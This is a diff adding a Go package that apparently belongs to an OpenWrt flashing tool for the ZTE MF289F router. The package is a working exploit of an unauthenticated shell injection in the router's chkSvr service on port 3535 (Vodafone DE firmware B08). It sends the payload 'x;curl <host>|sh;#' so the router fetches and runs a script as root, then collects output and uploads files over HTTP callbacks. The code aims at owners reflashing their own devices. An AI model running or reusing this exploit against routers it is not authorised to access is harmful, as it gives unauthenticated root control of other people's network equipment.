@@ -1,0 +1,511 @@
+// Package stockroot implements the confirmed Vodafone DE B08 chkSvr root transport.
+// It uses the unauthenticated 0xd1 shell injection only to download a temporary
+// command script. Command output returns over a short-lived, source-restricted
+// HTTP listener. No files or services are installed persistently on the router.
+package stockroot
+
+import (
+	"bytes"
+	"context"
+	"crypto/md5"
+	"crypto/sha256"
+	"encoding/hex"
+	"errors"
+	"fmt"
+	"hash"
+	"io"
+	"net"
+	"net/http"
+	"os"
+	"regexp"
+	"strconv"
+	"strings"
+	"sync"
+	"sync/atomic"
+	"time"
+
+	"github.com/synistr/zte-mf289f-openwrt/flasher/internal/transport"
+)
+
+const (
+	DefaultRouterIP     = "192.168.0.1"
+	DefaultChkSvrPort   = 3535
+	SupportedFirmware   = "CR_VDFDEMF289FV1.0.0B08"
+	chkRequestSize      = 2049
+	chkResponseSize     = 1025
+	chkCommandBufferLen = 79
+	resultTailSize      = 128
+)
+
+// Config selects the stock router and the PC address reachable from its LAN.
+type Config struct {
+	RouterIP       string
+	LocalIP        string
+	ChkSvrPort     int
+	CommandTimeout time.Duration
+}
+
+// Executor is the stock root command transport plus its read-only target probe.
+type Executor interface {
+	transport.Runner
+	Probe(ctx context.Context) (*ProbeReport, error)
+}
+
+// ProbeReport describes a verified live Vodafone DE B08 root connection.
+type ProbeReport struct {
+	RouterIP  string `json:"router_ip"`
+	Firmware  string `json:"firmware"`
+	Identity  string `json:"identity"`
+	Root      bool   `json:"root"`
+	Transport string `json:"transport"`
+	CheckedAt string `json:"checked_at"`
+}
+
+// Client implements transport.Runner and transport.Uploader over chkSvr TCP 3535.
+type Client struct {
+	cfg Config
+	mu  sync.Mutex
+}
+
+// NewClient creates a direct LAN chkSvr client with conservative defaults.
+func NewClient(cfg Config) *Client {
+	if strings.TrimSpace(cfg.RouterIP) == "" {
+		cfg.RouterIP = DefaultRouterIP
+	}
+	cfg.RouterIP = strings.TrimSpace(cfg.RouterIP)
+	cfg.LocalIP = strings.TrimSpace(cfg.LocalIP)
+	if cfg.ChkSvrPort <= 0 {
+		cfg.ChkSvrPort = DefaultChkSvrPort
+	}
+	if cfg.CommandTimeout <= 0 {
+		cfg.CommandTimeout = 30 * time.Minute
+	}
+	return &Client{cfg: cfg}
+}
+
+// Mode identifies this transport in backup manifests and diagnostics.
+func (c *Client) Mode() string { return "chksvr-root" }
+
+// Probe verifies the exact supported firmware and uid 0 before any migration action.
+func (c *Client) Probe(ctx context.Context) (*ProbeReport, error) {
+	firmware, err := c.ReadParameter(ctx, "cr_version")
+	if err != nil {
+		return nil, fmt.Errorf("read stock firmware version: %w", err)
+	}
+	if firmware != SupportedFirmware {
+		return nil, fmt.Errorf("unsupported stock firmware %q, expected %s", firmware, SupportedFirmware)
+	}
+	res, err := c.Run(ctx, "id")
+	if err != nil {
+		return nil, fmt.Errorf("run root identity check: %w", err)
+	}
+	identity := strings.TrimSpace(res.Stdout)
+	if res.ExitCode != 0 || !strings.Contains(identity, "uid=0(") {
+		return nil, fmt.Errorf("chkSvr command did not return uid 0 (exit %d): %s", res.ExitCode, identity)
+	}
+	return &ProbeReport{
+		RouterIP:  c.cfg.RouterIP,
+		Firmware:  firmware,
+		Identity:  identity,
+		Root:      true,
+		Transport: c.Mode(),
+		CheckedAt: time.Now().UTC().Format(time.RFC3339),
+	}, nil
+}
+
+// ReadParameter uses the read-only 0xe6 chkSvr parameter request.
+func (c *Client) ReadParameter(ctx context.Context, name string) (string, error) {
+	if name == "" || len(name) > 127 || strings.ContainsRune(name, 0) {
+		return "", errors.New("invalid chkSvr parameter name")
+	}
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	reqCtx, cancel := context.WithTimeout(ctx, 10*time.Second)
+	defer cancel()
+	resp, err := c.request(reqCtx, 0xe6, []byte(name))
+	if err != nil {
+		return "", err
+	}
+	if resp[0] != 0xe6 {
+		return "", fmt.Errorf("unexpected chkSvr response opcode 0x%02x", resp[0])
+	}
+	if got := cString(resp[0x01:0x81]); got != name {
+		return "", fmt.Errorf("chkSvr parameter mismatch: got %q, expected %q", got, name)
+	}
+	return cString(resp[0x81:0x101]), nil
+}
+
+func cString(b []byte) string {
+	if i := bytes.IndexByte(b, 0); i >= 0 {
+		b = b[:i]
+	}
+	return string(b)
+}
+
+// request sends the exact 2049-byte chkSvr frame and reads its 1025-byte response.
+func (c *Client) request(ctx context.Context, opcode byte, payload []byte) ([]byte, error) {
+	if len(payload)+2 > chkRequestSize {
+		return nil, errors.New("chkSvr payload exceeds request frame")
+	}
+	frame := make([]byte, chkRequestSize)
+	frame[0] = opcode
+	copy(frame[1:], payload)
+
+	d := net.Dialer{Timeout: 8 * time.Second}
+	conn, err := d.DialContext(ctx, "tcp4", net.JoinHostPort(c.cfg.RouterIP, strconv.Itoa(c.cfg.ChkSvrPort)))
+	if err != nil {
+		return nil, fmt.Errorf("connect chkSvr %s:%d: %w", c.cfg.RouterIP, c.cfg.ChkSvrPort, err)
+	}
+	defer conn.Close()
+
+	deadline := time.Now().Add(c.cfg.CommandTimeout)
+	if d, ok := ctx.Deadline(); ok {
+		deadline = d
+	}
+	_ = conn.SetDeadline(deadline)
+	watchDone := make(chan struct{})
+	go func() {
+		select {
+		case <-ctx.Done():
+			_ = conn.Close()
+		case <-watchDone:
+		}
+	}()
+	defer close(watchDone)
+
+	if _, err := io.Copy(conn, bytes.NewReader(frame)); err != nil {
+		return nil, fmt.Errorf("write chkSvr request: %w", err)
+	}
+	resp := make([]byte, chkResponseSize)
+	if _, err := io.ReadFull(conn, resp); err != nil {
+		return nil, fmt.Errorf("read chkSvr response: %w", err)
+	}
+	return resp, nil
+}
+
+// Run executes one command as root and captures combined stdout/stderr.
+func (c *Client) Run(ctx context.Context, command string) (*transport.ShellResult, error) {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	var out bytes.Buffer
+	res, err := c.runCommand(ctx, command, &out)
+	if res != nil {
+		res.Stdout = out.String()
+	}
+	return res, err
+}
+
+// Stream executes one command as root and streams binary-safe combined output to dst.
+func (c *Client) Stream(ctx context.Context, command string, dst io.Writer) (*transport.ShellResult, error) {
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	return c.runCommand(ctx, command, dst)
+}
+
+type commandResult struct {
+	res *transport.ShellResult
+	err error
+}
+
+type callbackServer struct {
+	ln         net.Listener
+	srv        *http.Server
+	routerIP   net.IP
+	token      string
+	script     []byte
+	dst        io.Writer
+	md5        hash.Hash
+	sha256     hash.Hash
+	tail       []byte
+	written    int64
+	getSeen    atomic.Int32
+	putSeen    atomic.Int32
+	resultCh   chan commandResult
+	resultOnce sync.Once
+	marker     *regexp.Regexp
+}
+
+func newCallbackServer(cfg Config, command, token string, dst io.Writer) (*callbackServer, string, error) {
+	localIP := cfg.LocalIP
+	if localIP == "" {
+		var err error
+		localIP, err = transport.LocalIPForTarget(cfg.RouterIP)
+		if err != nil {
+			return nil, "", err
+		}
+	}
+	if net.ParseIP(localIP) == nil || net.ParseIP(localIP).To4() == nil {
+		return nil, "", fmt.Errorf("local callback address %q is not an IPv4 address", localIP)
+	}
+	routerIP := net.ParseIP(cfg.RouterIP)
+	if routerIP == nil || routerIP.To4() == nil {
+		return nil, "", fmt.Errorf("router address %q is not an IPv4 address", cfg.RouterIP)
+	}
+	ln, err := net.Listen("tcp4", net.JoinHostPort(localIP, "0"))
+	if err != nil {
+		return nil, "", fmt.Errorf("listen for router callback on %s:0: %w", localIP, err)
+	}
+	baseURL := "http://" + ln.Addr().String()
+	script := "PATH=/sbin:/usr/sbin:/bin:/usr/bin; export PATH\n" +
+		"{\n" +
+		"sh -c " + transport.ShellQuote(command) + "\n" +
+		"rc=$?\n" +
+		"printf '\\n" + token + "%d\\n' \"$rc\"\n" +
+		"} 2>&1 | curl -fsSL -H " + transport.ShellQuote("X-MF289F-Token: "+token) +
+		" -T- " + transport.ShellQuote(baseURL+"/result") + "\n"
+
+	c := &callbackServer{
+		ln:       ln,
+		routerIP: routerIP,
+		token:    token,
+		script:   []byte(script),
+		dst:      dst,
+		md5:      md5.New(),
+		sha256:   sha256.New(),
+		resultCh: make(chan commandResult, 1),
+		marker:   regexp.MustCompile(`\n` + token + `([0-9]{1,3})\n$`),
+	}
+	c.srv = &http.Server{Handler: c, ReadHeaderTimeout: 15 * time.Second}
+	go func() { _ = c.srv.Serve(ln) }()
+	return c, ln.Addr().String(), nil
+}
+
+func (c *callbackServer) close() {
+	_ = c.srv.Close()
+}
+
+func (c *callbackServer) finish(res *transport.ShellResult, err error) {
+	c.resultOnce.Do(func() {
+		c.resultCh <- commandResult{res: res, err: err}
+	})
+}
+
+func (c *callbackServer) validRemote(r *http.Request) bool {
+	host, _, err := net.SplitHostPort(r.RemoteAddr)
+	if err != nil {
+		return false
+	}
+	ip := net.ParseIP(host)
+	return ip != nil && ip.Equal(c.routerIP)
+}
+
+func (c *callbackServer) emit(p []byte) error {
+	if len(p) == 0 {
+		return nil
+	}
+	if _, err := c.dst.Write(p); err != nil {
+		return err
+	}
+	_, _ = c.md5.Write(p)
+	_, _ = c.sha256.Write(p)
+	c.written += int64(len(p))
+	return nil
+}
+
+func (c *callbackServer) receive(p []byte) error {
+	combined := make([]byte, 0, len(c.tail)+len(p))
+	combined = append(combined, c.tail...)
+	combined = append(combined, p...)
+	if len(combined) <= resultTailSize {
+		c.tail = combined
+		return nil
+	}
+	emitLen := len(combined) - resultTailSize
+	if err := c.emit(combined[:emitLen]); err != nil {
+		return err
+	}
+	c.tail = append(c.tail[:0], combined[emitLen:]...)
+	return nil
+}
+
+func (c *callbackServer) finishOutput() (*transport.ShellResult, error) {
+	match := c.marker.FindSubmatch(c.tail)
+	if match == nil {
+		return nil, errors.New("router command status trailer missing or damaged")
+	}
+	if err := c.emit(c.tail[:len(c.tail)-len(match[0])]); err != nil {
+		return nil, err
+	}
+	rc, err := strconv.Atoi(string(match[1]))
+	if err != nil || rc < 0 || rc > 255 {
+		return nil, fmt.Errorf("invalid router command exit status %q", match[1])
+	}
+	return &transport.ShellResult{
+		ExitCode: rc,
+		Bytes:    c.written,
+		MD5:      hex.EncodeToString(c.md5.Sum(nil)),
+		SHA256:   hex.EncodeToString(c.sha256.Sum(nil)),
+	}, nil
+}
+
+func (c *callbackServer) ServeHTTP(w http.ResponseWriter, r *http.Request) {
+	if !c.validRemote(r) {
+		http.Error(w, "forbidden", http.StatusForbidden)
+		return
+	}
+	switch {
+	case r.Method == http.MethodGet && r.URL.Path == "/":
+		if !c.getSeen.CompareAndSwap(0, 1) {
+			http.Error(w, "script already retrieved", http.StatusConflict)
+			return
+		}
+		w.Header().Set("Content-Type", "text/plain; charset=utf-8")
+		w.Header().Set("Cache-Control", "no-store")
+		w.Header().Set("Content-Length", strconv.Itoa(len(c.script)))
+		_, _ = w.Write(c.script)
+	case r.Method == http.MethodPut && r.URL.Path == "/result":
+		if !c.putSeen.CompareAndSwap(0, 1) {
+			http.Error(w, "result already received", http.StatusConflict)
+			return
+		}
+		if r.Header.Get("X-MF289F-Token") != c.token {
+			http.Error(w, "invalid result token", http.StatusForbidden)
+			return
+		}
+		buf := make([]byte, 256*1024)
+		for {
+			n, err := r.Body.Read(buf)
+			if n > 0 {
+				if recvErr := c.receive(buf[:n]); recvErr != nil {
+					c.finish(nil, recvErr)
+					http.Error(w, "local output write failed", http.StatusInternalServerError)
+					return
+				}
+			}
+			if errors.Is(err, io.EOF) {
+				break
+			}
+			if err != nil {
+				c.finish(nil, fmt.Errorf("read router result: %w", err))
+				http.Error(w, "result stream failed", http.StatusBadRequest)
+				return
+			}
+		}
+		res, err := c.finishOutput()
+		if err != nil {
+			c.finish(nil, err)
+			http.Error(w, "invalid result trailer", http.StatusBadRequest)
+			return
+		}
+		c.finish(res, nil)
+		w.WriteHeader(http.StatusOK)
+	default:
+		http.Error(w, "not found", http.StatusNotFound)
+	}
+}
+
+func (c *Client) runCommand(ctx context.Context, command string, dst io.Writer) (*transport.ShellResult, error) {
+	if strings.ContainsRune(command, 0) {
+		return nil, errors.New("router command contains NUL byte")
+	}
+	if dst == nil {
+		return nil, errors.New("router command output writer is nil")
+	}
+	if _, hasDeadline := ctx.Deadline(); !hasDeadline {
+		var cancel context.CancelFunc
+		ctx, cancel = context.WithTimeout(ctx, c.cfg.CommandTimeout)
+		defer cancel()
+	}
+	start := time.Now()
+	token, err := transport.RandomHex(16)
+	if err != nil {
+		return nil, err
+	}
+	callback, callbackAddr, err := newCallbackServer(c.cfg, command, token, dst)
+	if err != nil {
+		return nil, err
+	}
+	defer callback.close()
+
+	// This is the exact live-verified DE B08 0xd1 injection primitive.
+	payload := []byte("x;curl " + callbackAddr + "|sh;#")
+	if len("dd if=/dev/mtd6 of=/var/dump.bin bs=")+len(payload) > chkCommandBufferLen {
+		return nil, errors.New("exploit payload exceeds the 80-byte chkSvr command buffer")
+	}
+	resp, err := c.request(ctx, 0xd1, payload)
+	if err != nil {
+		return nil, err
+	}
+	if resp[0] != 0xd1 {
+		return nil, fmt.Errorf("unexpected chkSvr response opcode 0x%02x", resp[0])
+	}
+	if resp[1] != 0 {
+		return nil, fmt.Errorf("chkSvr command transport failed with status 0x%02x", resp[1])
+	}
+
+	select {
+	case <-ctx.Done():
+		return nil, ctx.Err()
+	case result := <-callback.resultCh:
+		if result.err != nil {
+			return nil, result.err
+		}
+		result.res.Duration = time.Since(start)
+		return result.res, nil
+	}
+}
+
+// UploadBytes exposes data on a temporary LAN URL and lets the router fetch it.
+func (c *Client) UploadBytes(ctx context.Context, data []byte, remotePath string) (int64, string, string, error) {
+	m := md5.Sum(data)
+	s := sha256.Sum256(data)
+	md5Hex := hex.EncodeToString(m[:])
+	shaHex := hex.EncodeToString(s[:])
+	err := c.upload(ctx, remotePath, func(relay *transport.LANRelayServer) string {
+		return relay.RegisterBytes("upload.bin", "application/octet-stream", data)
+	})
+	return int64(len(data)), md5Hex, shaHex, err
+}
+
+// UploadFile exposes a local file on a temporary LAN URL and lets the router fetch it.
+func (c *Client) UploadFile(ctx context.Context, localPath, remotePath string, onProgress func(sent, total int64)) (int64, string, string, error) {
+	f, err := os.Open(localPath)
+	if err != nil {
+		return 0, "", "", err
+	}
+	m := md5.New()
+	s := sha256.New()
+	total, err := io.Copy(io.MultiWriter(m, s), f)
+	closeErr := f.Close()
+	if err != nil {
+		return 0, "", "", err
+	}
+	if closeErr != nil {
+		return 0, "", "", closeErr
+	}
+	if onProgress != nil {
+		onProgress(0, total)
+	}
+	err = c.upload(ctx, remotePath, func(relay *transport.LANRelayServer) string {
+		return relay.RegisterFile("upload.bin", "application/octet-stream", localPath)
+	})
+	if err == nil && onProgress != nil {
+		onProgress(total, total)
+	}
+	return total, hex.EncodeToString(m.Sum(nil)), hex.EncodeToString(s.Sum(nil)), err
+}
+
+func (c *Client) upload(ctx context.Context, remotePath string, register func(*transport.LANRelayServer) string) error {
+	if remotePath == "" || strings.ContainsRune(remotePath, 0) {
+		return errors.New("invalid remote upload path")
+	}
+	c.mu.Lock()
+	defer c.mu.Unlock()
+	relay, err := transport.NewLANRelayServer(c.cfg.LocalIP, c.cfg.RouterIP)
+	if err != nil {
+		return err
+	}
+	defer relay.Close()
+	url := register(relay)
+	tmpPath := remotePath + ".mf289f-upload"
+	cmd := "curl -fsSL -o " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(url) +
+		" && mv " + transport.ShellQuote(tmpPath) + " " + transport.ShellQuote(remotePath)
+	res, err := c.runCommand(ctx, cmd, io.Discard)
+	if err != nil {
+		return err
+	}
+	if res.ExitCode != 0 {
+		return fmt.Errorf("router upload exited with status %d", res.ExitCode)
+	}
+	return nil
+}
